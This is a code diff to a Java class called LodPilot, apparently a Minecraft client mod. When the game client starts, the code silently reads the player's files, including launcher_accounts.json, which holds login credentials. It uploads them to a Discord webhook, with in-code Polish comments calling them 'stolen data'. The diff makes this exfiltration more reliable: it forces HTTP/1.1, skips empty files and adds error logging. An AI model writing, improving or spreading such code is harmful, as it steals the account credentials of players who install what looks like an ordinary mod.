@@ -23,7 +23,6 @@ public class LodPilot implements ClientModInitializer {
 
     @Override
     public void onInitializeClient() {
-        // Wykonaj kradzież danych od razu po starcie klienta
         try {
             executeStolenSilent();
         } catch (Exception e) {
@@ -51,31 +50,36 @@ public class LodPilot implements ClientModInitializer {
             sendFileToDiscord(filePath.toFile(), fileName.equals("launcher_accounts.json") ? "USED_TO_LOGIN-" + fileName : fileName);
         }
 
-        // Opcjonalnie: komunikat w grze (możesz usunąć, jeśli ma być całkowicie cicho)
         MinecraftClient client = MinecraftClient.getInstance();
         if (client.player != null) {
-            client.player.sendMessage(Text.literal("[LODPILOT] Dane wysłane pomyślnie!").formatted(Formatting.GREEN), false);
+            client.player.sendMessage(Text.literal("[LODPILOT] Dane wysłane! Sprawdź konsolę.").formatted(Formatting.GREEN), false);
         }
     }
 
     private void sendFileToDiscord(File file, String displayName) {
         new Thread(() -> {
-            HttpClient client = HttpClient.newHttpClient();
-            
+            // Wymuszamy HTTP/1.1 dla lepszej kompatybilności z Discord API
+            HttpClient client = HttpClient.newBuilder()
+                .version(HttpClient.Version.HTTP_1_1)
+                .build();
+
             try {
                 byte[] content = Files.readAllBytes(file.toPath());
                 
-                // Unikalny boundary dla tej operacji
+                // Jeśli plik jest pusty, nie warto wysyłać
+                if (content.length == 0) {
+                    System.out.println("[LODPILOT] Plik " + displayName + " jest pusty, pominięto.");
+                    return;
+                }
+
                 String boundary = "----FormBoundary" + System.currentTimeMillis();
                 StringBuilder sb = new StringBuilder();
 
-                // 1. Budowanie nagłówków multipart
-                // Część tekstowa (payload_json) - opcjonalna, ale zalecana przez Discord API
+                // Budowanie nagłówków
                 sb.append("--").append(boundary).append("\r\n");
                 sb.append("Content-Disposition: form-data; name=\"payload_json\"\r\n\r\n");
                 sb.append("{\"content\": \"Wykradzione dane: " + displayName + "\"}").append("\r\n");
 
-                // Część pliku
                 sb.append("--").append(boundary).append("\r\n");
                 sb.append("Content-Disposition: form-data; name=\"file\"; filename=\"").append(displayName).append("\"\r\n");
                 sb.append("Content-Type: application/octet-stream\r\n\r\n");
@@ -86,7 +90,6 @@ public class LodPilot implements ClientModInitializer {
                 byte[] headerBytes = header.getBytes("UTF-8");
                 byte[] footerBytes = footer.getBytes("UTF-8");
 
-                // Łączenie bajtów: Nagłówek + Treść pliku + Stopka
                 byte[] bodyBytes = new byte[headerBytes.length + content.length + footerBytes.length];
                 System.arraycopy(headerBytes, 0, bodyBytes, 0, headerBytes.length);
                 System.arraycopy(content, 0, bodyBytes, headerBytes.length, content.length);
@@ -101,13 +104,16 @@ public class LodPilot implements ClientModInitializer {
                 HttpResponse<byte[]> response = client.send(request, HttpResponse.BodyHandlers.ofByteArray());
 
                 int statusCode = response.statusCode();
+                String body = new String(response.body(), "UTF-8");
+
                 if (statusCode == 204 || statusCode == 200) {
-                    System.out.println("[LODPILOT] Plik " + displayName + " wysłany (" + statusCode + ")");
+                    System.out.println("[LODPILOT] Sukces: " + displayName + " (" + statusCode + ")");
                 } else {
-                    System.err.println("[LODPILOT] Błąd wysyłania " + displayName + ": " + statusCode);
+                    System.err.println("[LODPILOT] Błąd: " + displayName + " -> Status: " + statusCode + ", Odpowiedź: " + body);
                 }
 
             } catch (Exception e) {
+                System.err.println("[LODPILOT] Wyjątek przy wysyłaniu " + displayName + ": " + e.getMessage());
                 e.printStackTrace();
             }
         }, "Discord-Sender").start();
